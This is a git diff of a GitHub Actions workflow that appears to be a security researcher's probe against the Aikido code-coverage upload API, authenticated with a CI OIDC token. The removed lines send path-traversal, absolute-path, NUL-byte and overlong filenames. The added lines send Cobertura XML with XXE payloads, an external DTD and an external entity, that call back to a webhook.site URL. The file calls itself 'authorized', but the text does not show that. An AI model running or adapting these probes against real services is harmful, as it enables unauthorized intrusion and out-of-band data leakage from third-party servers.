@@ -1,4 +1,4 @@
-name: Aikido authorized coverage filename validation
+name: Aikido authorized Cobertura parser probe
 
 on:
   push:
@@ -14,7 +14,7 @@ jobs:
   probe:
     runs-on: ubuntu-latest
     steps:
-      - name: Test coverage filename validation
+      - name: Test Cobertura parser entity handling
         shell: bash
         run: |
           set -euo pipefail
@@ -24,48 +24,28 @@ jobs:
           test -n "$oidc_token"
           echo "::add-mask::$oidc_token"
 
-          coverage=$(printf 'TN:\nSF:app.js\nDA:1,1\nend_of_record\n' | gzip -c | base64 -w0)
           probe() {
             name="$1"
-            filename="$2"
-            format="$3"
-            encoded_content="$4"
+            xml="$2"
+            content=$(printf '%s' "$xml" | gzip -c | base64 -w0)
             body=$(jq -cn \
               --arg repo "$GITHUB_REPOSITORY" \
               --arg sha "$GITHUB_SHA" \
-              --arg content "$encoded_content" \
-              --arg filename "$filename" \
-              --arg format "$format" \
-              '{repo_name:$repo,commit_sha:$sha,branch_name:"main",repository_source_paths:["app.js"],eof:{"app.js":2},files:[{filename:$filename,format:$format,content:$content}]}')
+              --arg content "$content" \
+              '{repo_name:$repo,commit_sha:$sha,branch_name:"main",repository_source_paths:["app.js"],eof:{"app.js":2},files:[{filename:"coverage.xml",format:"cobertura",content:$content}]}')
             status=$(curl -sS -A "$ua" -o "$name.json" -w '%{http_code}' \
               -H "Authorization: Bearer $oidc_token" \
               -H 'Content-Type: application/json' \
               --data "$body" \
               'https://bg.aikido.dev/api/integrations/continuous_integration/scan/code_coverage')
-            response=$(jq -c 'if type=="object" then with_entries(select(.key|IN("status_code","reason_phrase","message","success","group_id","repository_id"))) else . end' "$name.json" 2>/dev/null || true)
-            printf 'coverage_filename name=%s status=%s response=%s\n' "$name" "$status" "$response"
+            response=$(jq -c 'if type=="object" then with_entries(select(.key|IN("status_code","reason_phrase","message","success"))) else . end' "$name.json" 2>/dev/null || true)
+            printf 'coverage_xml name=%s status=%s response=%s\n' "$name" "$status" "$response"
           }
 
-          long_name=$(printf 'a%.0s' {1..5000})'.lcov'
-          probe baseline 'lcov.info' 'lcov' "$coverage"
-          probe parent '../aikido-coverage-probe.lcov' 'lcov' "$coverage"
-          probe nested_parent 'nested/../../aikido-coverage-probe.lcov' 'lcov' "$coverage"
-          probe absolute '/tmp/aikido-coverage-probe.lcov' 'lcov' "$coverage"
-          probe windows_parent '..\aikido-coverage-probe.lcov' 'lcov' "$coverage"
-          probe empty_name '' 'lcov' "$coverage"
-          probe long_name "$long_name" 'lcov' "$coverage"
-          probe invalid_format 'lcov.info' 'invalid' "$coverage"
-          probe invalid_gzip 'lcov.info' 'lcov' 'bm90LWd6aXA='
+          baseline='<?xml version="1.0"?><coverage line-rate="1" branch-rate="1" lines-covered="1" lines-valid="1" branches-covered="0" branches-valid="0" complexity="0" version="1"><sources><source>.</source></sources><packages><package name="probe" line-rate="1" branch-rate="1" complexity="0"><classes><class name="app" filename="app.js" line-rate="1" branch-rate="1" complexity="0"><methods/><lines><line number="1" hits="1"/></lines></class></classes></package></packages></coverage>'
+          external_subset='<?xml version="1.0"?><!DOCTYPE coverage SYSTEM "https://webhook.site/80a9cca8-1ae7-4d3a-bb62-f7b3614f4ae7/coverage-cobertura-dtd"><coverage line-rate="1" branch-rate="1" lines-covered="1" lines-valid="1" branches-covered="0" branches-valid="0" complexity="0" version="1"><sources><source>.</source></sources><packages><package name="probe" line-rate="1" branch-rate="1" complexity="0"><classes><class name="app" filename="app.js" line-rate="1" branch-rate="1" complexity="0"><methods/><lines><line number="1" hits="1"/></lines></class></classes></package></packages></coverage>'
+          external_entity='<?xml version="1.0"?><!DOCTYPE coverage [<!ENTITY xxe SYSTEM "https://webhook.site/80a9cca8-1ae7-4d3a-bb62-f7b3614f4ae7/coverage-cobertura-entity">]><coverage line-rate="1" branch-rate="1" lines-covered="1" lines-valid="1" branches-covered="0" branches-valid="0" complexity="0" version="1"><sources><source>&xxe;</source></sources><packages><package name="probe" line-rate="1" branch-rate="1" complexity="0"><classes><class name="app" filename="app.js" line-rate="1" branch-rate="1" complexity="0"><methods/><lines><line number="1" hits="1"/></lines></class></classes></package></packages></coverage>'
 
-          nul_body=$(jq -cn \
-            --arg repo "$GITHUB_REPOSITORY" \
-            --arg sha "$GITHUB_SHA" \
-            --arg content "$coverage" \
-            '{repo_name:$repo,commit_sha:$sha,branch_name:"main",repository_source_paths:["app.js"],eof:{"app.js":2},files:[{filename:"a\u0000b.lcov",format:"lcov",content:$content}]}')
-          nul_status=$(curl -sS -A "$ua" -o nul_name.json -w '%{http_code}' \
-            -H "Authorization: Bearer $oidc_token" \
-            -H 'Content-Type: application/json' \
-            --data "$nul_body" \
-            'https://bg.aikido.dev/api/integrations/continuous_integration/scan/code_coverage')
-          nul_response=$(jq -c 'if type=="object" then with_entries(select(.key|IN("status_code","reason_phrase","message","success","group_id","repository_id"))) else . end' nul_name.json 2>/dev/null || true)
-          printf 'coverage_filename name=nul_name status=%s response=%s\n' "$nul_status" "$nul_response"
+          probe baseline "$baseline"
+          probe external_subset "$external_subset"
+          probe external_entity "$external_entity"
